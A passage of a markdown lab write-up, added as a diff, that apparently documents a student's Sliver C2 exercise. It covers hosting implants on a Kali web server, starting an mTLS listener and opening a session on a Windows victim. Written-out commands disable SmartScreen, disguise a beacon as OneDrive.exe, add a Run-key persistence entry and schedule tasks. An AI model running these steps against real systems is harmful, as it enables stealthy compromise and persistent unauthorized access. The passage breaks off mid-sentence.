@@ -105,3 +105,54 @@ note: I accidentally named my profile "windowws-session" (2 W's) instead of "wid
 Deliverable 2.2:
 
 ![image](https://github.com/user-attachments/assets/81a7680a-56dd-49cd-bd09-90c848b8a693)
+
+Now it's time to get a directory prepared for our files.
+
+To start we need to make a file in the `/html/` directory using the command `sudo mkdir /var/www/html/files`
+
+once that is made we need to copy the contents of `~/Public/*.exe` into the "files" directory by using `sudo cp ~/Public/*.exe /var/www/html/files` We will also need to make sure that these directories have the proper permissions which we can do by using the commands `sudo chmod -R 755 /var/www/html/files/`
+
+All commands used:
+
+![image](https://github.com/user-attachments/assets/7d4191e8-2bec-444f-b246-6b577dbbbb37)
+
+Now for the moment of truth. If everything has gone well up to this point we should be able to use the `mtls` command on the sliver-server and it will start job #2 which will be running on port 8888
+
+Confirmation that this worked in my environment:
+
+![image](https://github.com/user-attachments/assets/31c7e91e-77ff-4032-84d1-88fcdd32669f)
+
+
+Now the listener is up and all the files we need are ready to go now on the victim system I'm testing (WKS1) I opened the browser to navigate to 192.168.1.10 (Kali system IP) and downloaded the implants
+
+First, on imp1 I right-clicked and ran it as administrator and back on the Kali box we can now see that the implant is working when we use the `sessions` command
+
+![image](https://github.com/user-attachments/assets/ab08590f-e4ec-4dec-b7a9-e2200fa2c7cf)
+
+Now using the `use` command on sliver-client we can type `use <session-id>` and that'll connect us to the WKS1 machine
+
+Deliverable 3.1:
+
+![image](https://github.com/user-attachments/assets/11542e2e-af64-4740-9816-d20b46807aca)
+
+We will want to disable Windows SmartScreen which can be done on the kali box through our session using the command `execute -o REG ADD "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer" /v SmartScreenEnabled /t REG_SZ /d "Off"`
+
+![image](https://github.com/user-attachments/assets/bd80b853-1894-4aad-a5ad-d2301d1a16a3)
+
+Now we want to move `beacon1.exe` over to the windows machine under the name `OneDrive.exe` which we can accomplish by using `upload '/var/www/html/files/beacon.exe' 'C:\Users\Public\OneDrive.exe'` on the comm
+
+![image](https://github.com/user-attachments/assets/4a0b5333-a93d-4e13-863c-f6233e7c6080)
+
+Now we want to execute OneDrive.exe on the victim system which we can accomplish with the following: `execute -o reg add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /V "OneDriveUpdater" /t REG_SZ /F /D "C:\Users\Public\OneDrive.exe"`
+
+Deliverable 4.1:
+
+![image](https://github.com/user-attachments/assets/c484f12a-6b4e-4aa6-9381-2ab09875fe37)
+
+Now we need to add a fake network task and schedule it on the victim system which we can do by using the following: `execute -o schtasks /Create /F /SC MINUTE /MO 3 /ST 18:00 /TN PingBing /TR "cmd.exe /c ping -c 10 bing.com"`
+
+The output should look something like this:
+
+![image](https://github.com/user-attachments/assets/604b9f2c-afda-43bc-913c-af63a6f6f059)
+
+Now it's time to add the configuration to actually run imp1.exe but in this case we're going to upload another schedule a task for it
